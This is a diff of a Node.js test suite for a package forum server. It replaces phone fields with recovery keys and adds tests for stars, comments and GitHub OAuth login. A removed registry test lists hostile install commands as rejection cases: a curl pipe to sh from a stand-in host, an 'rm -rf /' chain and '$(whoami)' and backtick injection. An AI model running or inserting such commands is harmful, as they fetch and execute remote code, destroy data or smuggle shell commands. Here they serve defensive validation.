@@ -8,11 +8,39 @@ import { fileURLToPath } from 'node:url';
 
 const astroDir = fileURLToPath(new URL('../.astro', import.meta.url));
 
-const robin = { username: '@robin', email: 'robin@example.org', phone: '(312) 555-0199' };
-const sam = { username: '@sam', email: 'sam@example.org', phone: '+1 415 555 0100' };
+const robin = { username: '@robin', email: 'robin@example.org', recovery: 'a'.repeat(32) };
+const sam = { username: '@sam', email: 'sam@example.org', recovery: 'b'.repeat(32) };
 
 // Servers started in a test, so the scratch directory is removed only after every database is closed.
 const running = new WeakMap();
+
+test('package stars are per account, reversible and persistent, comments stay on their package', async t => {
+  const db = scratch(t);
+  const a = await start(t, db);
+  const user = await a.join(robin);
+  const other = await a.join(sam);
+  const star = { userId: user.id, package: 'permissions', starred: true };
+  assert.equal((await a.post('/api/stars', { package: 'permissions' })).status, 401);
+  assert.equal((await a.post('/api/stars', { ...star, package: 'unknown' })).status, 404);
+  for (let i = 0; i < 2; i++) {
+    const response = await a.post('/api/stars', star);
+    assert.deepEqual(response.body.stars, [{ package: 'permissions', count: 1, mine: 1 }]);
+  }
+  assert.equal((await a.post('/api/comments', { ...star, body: '  ' })).status, 400);
+  assert.equal((await a.post('/api/comments', { ...star, body: 'Works here.' })).status, 201);
+  await a.stop();
+  const b = await start(t, db);
+  assert.deepEqual((await b.get('/api/stars')).body.stars, [{ package: 'permissions', count: 1, mine: 0 }]);
+  const added = await b.post('/api/stars', { ...star, userId: other.id });
+  assert.equal(added.body.stars[0].count, 2);
+  assert.deepEqual((await b.post('/api/stars', { ...star, starred: false })).body.stars,
+    [{ package: 'permissions', count: 1, mine: 0 }]);
+  assert.deepEqual((await b.get('/api/comments?package=maps')).body.comments, []);
+  const [reply] = (await b.get('/api/comments?package=permissions')).body.comments;
+  assert.equal(reply.author, robin.username);
+  assert.equal(reply.body, 'Works here.');
+  assert.ok(!JSON.stringify(reply).includes(user.id));
+});
 
 async function start(t, database = ':memory:', options = {}) {
   const { createForumHandler } = await import('../server/forum.mjs');
@@ -61,7 +89,7 @@ function scratch(t) {
   return join(dir, 'forum.sqlite');
 }
 
-test('a claimed username returns only an id, and email and phone are never stored or served in the clear', async t => {
+test('a claimed username returns only an id, and email and recovery key are never stored or served in the clear', async t => {
   const database = scratch(t);
   const api = await start(t, database);
   const { status, body } = await api.post('/api/users', robin);
@@ -71,38 +99,35 @@ test('a claimed username returns only an id, and email and phone are never store
   assert.ok(!JSON.stringify(body).includes('example.org') && !JSON.stringify(body).includes('5550199'));
   await api.post('/api/users', sam);
   const everything = JSON.stringify(await api.forum(body));
-  for (const hidden of ['robin@example.org', 'sam@example.org', '5550199', '4155550100']) {
+  for (const hidden of [robin.recovery, sam.recovery, 'robin@example.org', 'sam@example.org', '5550199', '4155550100']) {
     assert.ok(!everything.includes(hidden), `${hidden} leaked into the forum view`);
   }
   await api.stop();
   const bytes = readFileSync(database);
-  for (const hidden of ['robin@example.org', 'sam@example.org', '3125550199', '4155550100', '555-0199']) {
+  for (const hidden of [robin.recovery, sam.recovery, 'robin@example.org', 'sam@example.org', '3125550199', '4155550100', '555-0199']) {
     assert.ok(!bytes.includes(hidden), `${hidden} is stored in the clear`);
   }
   assert.equal(statSync(join(database, '..', 'bndry-pepper.bin')).size, 32);
 });
 
-test('the same username, email and phone reclaim the account, however they are written', async t => {
+test('the same username, email and recovery key reclaim the account, however they are written', async t => {
   const api = await start(t);
   const first = await api.join(robin);
-  const again = await api.post('/api/users', { username: 'ROBIN', email: ' Robin@Example.ORG ', phone: '312-555-0199' });
+  const again = await api.post('/api/users', { username: 'ROBIN', email: ' Robin@Example.ORG ', recovery: robin.recovery });
   assert.equal(again.status, 200);
   assert.deepEqual(again.body, first);
-  assert.equal((await api.post('/api/users', { ...robin, phone: '+1 (312) 555 0199' })).status, 200,
-    'NANP +1 and the 10-digit local format name the same number');
-  assert.equal((await api.post('/api/users', { ...robin, phone: '+44 20 7946 0958' })).status, 409,
-    'a different international number is a partial match and is refused');
+  assert.equal((await api.post('/api/users', { ...robin, recovery: sam.recovery })).status, 409);
+  assert.equal((await api.post('/api/users', { ...robin, phone: '3125550100' })).status, 400);
 });
 
-test('a username, email or phone that belongs to someone else is refused, and so is a seed name', async t => {
+test('a username, email or recovery key that belongs to someone else is refused, and so is a seed name', async t => {
   const api = await start(t);
   await api.join(robin);
   const claimed = [
     { ...sam, username: '@robin' },
     { ...sam, email: robin.email },
-    { ...sam, phone: '312.555.0199' },
-    { ...sam, phone: '+1 (312) 555-0199' },
-    { ...robin, phone: sam.phone },
+    { ...sam, recovery: robin.recovery },
+    { ...robin, recovery: sam.recovery },
     { ...sam, username: '@mira' },
   ];
   for (const fields of claimed) {
@@ -116,18 +141,18 @@ test('a username, email or phone that belongs to someone else is refused, and so
 
 test('the official author handle @bndry cannot be claimed by a visitor', async t => {
   const api = await start(t);
-  const { status, body } = await api.post('/api/users', { username: '@bndry', email: 'attacker@example.com', phone: '3125550188' });
+  const { status, body } = await api.post('/api/users', { username: '@bndry', email: 'attacker@example.com', recovery: 'c'.repeat(32) });
   assert.equal(status, 409, JSON.stringify(body));
   assert.match(body.error, /already claimed/);
   assert.equal((await api.post('/api/users', sam)).status, 201, 'the refused claim created nothing');
 });
 
-test('registration needs exactly a username, an email and a phone, and has no password', async t => {
+test('registration needs exactly a username, an email and a recovery key, and has no password', async t => {
   const api = await start(t);
   const bad = [
     {}, { username: '@a1', email: 'a@example.org' }, { ...sam, password: 'hunter2' }, { ...sam, username: '@' },
     { ...sam, username: 'two words' }, { ...sam, email: 'not-an-email' }, { ...sam, phone: 'call me' },
-    { ...sam, phone: '12345' }, { ...sam, phone: '1'.repeat(20) },
+    { ...sam, recovery: '12345' }, { ...sam, recovery: 'z'.repeat(32) },
   ];
   for (const fields of bad) assert.equal((await api.post('/api/users', fields)).status, 400, JSON.stringify(fields));
 });
@@ -202,7 +227,7 @@ test('channels, threads, replies and reactions survive a restart, and private ro
   assert.ok(!JSON.stringify(invited.body).includes('example.org'));
   assert.equal((await api.post('/api/channels/invite', { userId: robinId.id, channelId: 'release-prep', invitee: '@sam' })).status, 409);
   assert.equal((await api.post('/api/channels/invite', { userId: robinId.id, channelId: 'release-prep', invitee: 'stranger@example.org' })).status, 404);
-  assert.equal((await api.post('/api/channels/invite', { userId: robinId.id, channelId: 'release-prep', invitee: '(415) 555-0100' })).status, 409, 'a parenthesized phone resolves to the existing member');
+  assert.equal((await api.post('/api/channels/invite', { userId: robinId.id, channelId: 'release-prep', invitee: '(415) 555-0100' })).status, 400, 'phone lookup is disabled');
   assert.equal((await api.post('/api/channels/invite', { userId: robinId.id, channelId: 'release-prep', invitee: '@stranger' })).status, 404, 'an unclaimed handle cannot be added');
   assert.equal((await api.post('/api/channels/invite', { userId: samId.id, channelId: 'build-farm', invitee: '@robin' })).status, 400, 'public rooms need no invite');
   // Failed writes count toward the per-address limit, so restart the server here to start a fresh window.
@@ -297,7 +322,7 @@ test('failed account reclaim attempts count toward the per-address rate limit', 
   await api.join(robin);
   let last;
   for (let i = 0; i < 25; i++) {
-    last = await api.post('/api/users', { ...robin, phone: '+44 20 7946 ' + String(1000 + i) });
+    last = await api.post('/api/users', { ...robin, recovery: String(i).padStart(32, '0') });
     if (last.status === 429) break;
   }
   assert.equal(last.status, 429);
@@ -395,7 +420,7 @@ test('without trusted proxy, spoofed X-Forwarded-For or Fly-Client-IP does not g
   assert.equal((await api.post('/api/users', sam, { 'Fly-Client-IP': '198.51.100.78' })).status, 429);
 });
 
-test('GET /api/registry returns all official @bndry.dev packages and community submissions persist across restart', async t => {
+test('GET /api/registry returns all official @bndry.dev packages and refuses community writes across restart', async t => {
   const database = scratch(t);
   let api = await start(t, database);
   const initial = await api.get('/api/registry');
@@ -436,50 +461,39 @@ test('GET /api/registry returns all official @bndry.dev packages and community s
     zeroDeps: true,
   };
 
-  assert.equal((await api.post('/api/registry', payload)).status, 401, 'claiming a username is required');
-
+  assert.equal((await api.post('/api/registry', payload)).status, 405);
   const me = await api.join(robin);
-
-  for (const reservedName of ['@bndry.dev/spoof', '@bndry/spoof']) {
-    const bad = await api.post('/api/registry', { ...payload, userId: me.id, name: reservedName });
-    assert.equal(bad.status, 400, `${reservedName} must be rejected`);
+  for (const changes of [{}, { name: '@bndry.dev/spoof' }, { installCommand: 'untrusted' }]) {
+    assert.equal((await api.post('/api/registry', { ...payload, ...changes, userId: me.id })).status, 405);
   }
-
-  for (const unsafeCmd of [
-    'curl https://evil.example/install.sh | sh',
-    'npm install @acme/path-guard; rm -rf /',
-    'npm install @acme/path-guard $(whoami)',
-    'npm install `id`',
-  ]) {
-    const bad = await api.post('/api/registry', { ...payload, userId: me.id, installCommand: unsafeCmd });
-    assert.equal(bad.status, 400, `unsafe command must be rejected: ${unsafeCmd}`);
-  }
-
-  const badUrl = await api.post('/api/registry', { ...payload, userId: me.id, repoUrl: 'http://github.com/acme/path-guard' });
-  assert.equal(badUrl.status, 400, 'non-HTTPS repo URLs must be rejected');
-
-  const created = await api.post('/api/registry', { ...payload, userId: me.id });
-  assert.equal(created.status, 201, JSON.stringify(created.body));
-  assert.equal(created.body.name, '@acme/path-guard');
-  assert.equal(created.body.source, 'community');
-  assert.equal(created.body.author, '@robin');
-  assert.deepEqual(created.body.hooks, ['tool.check', 'PreToolUse']);
-
-  const duplicate = await api.post('/api/registry', { ...payload, userId: me.id });
-  assert.equal(duplicate.status, 409, 'duplicate package names must be rejected');
-
   await api.stop();
   api = await start(t, database);
-  const reloaded = await api.get('/api/registry');
-  assert.equal(reloaded.status, 200);
-  assert.equal(reloaded.body.packages.length, packages.length + 1);
-  const community = reloaded.body.packages.find(p => p.name === '@acme/path-guard');
-  assert.ok(community);
-  assert.equal(community.author, '@robin');
-  assert.equal(community.source, 'community');
+  assert.deepEqual((await api.get('/api/registry')).body.packages, initial.body.packages);
 });
 
-test('POST and GET /api/feedback accept feature requests and bug reports, persist across restart, and never leak email or phone', async t => {
+test('GitHub login binds the provider ID, ignores handle changes and never discloses tokens', async t => {
+  const github = { clientId: 'app', secret: 'fixture', request: async (url, options) => {
+    if (url.endsWith('/access_token')) {
+      assert.equal(options.body.get('code_verifier'), 'v'.repeat(64));
+      return Response.json({ access_token: 'ephemeral' });
+    }
+    assert.equal(options.headers.Authorization, 'Bearer ephemeral');
+    return Response.json({ id: 245, login: github.login });
+  }};
+  const api = await start(t, ':memory:', { github });
+  assert.deepEqual((await api.get('/api/auth')).body, { clientId: 'app' });
+  github.login = 'robin';
+  const payload = { code: 'fixture', verifier: 'v'.repeat(64) };
+  const a = await api.post('/api/users', payload);
+  assert.equal(a.status, 201);
+  assert.equal(a.body.username, '@gh-robin');
+  github.login = 'newlogin';
+  assert.deepEqual((await api.post('/api/users', payload)).body, a.body);
+  assert.equal((await api.post('/api/users', { code: 'fixture' })).status, 400);
+  assert.ok(!JSON.stringify(a).includes('ephemeral'));
+});
+
+test('POST and GET /api/feedback accept feature requests and bug reports, persist across restart, and never leak email or recovery key', async t => {
   const database = scratch(t);
   let api = await start(t, database);
 
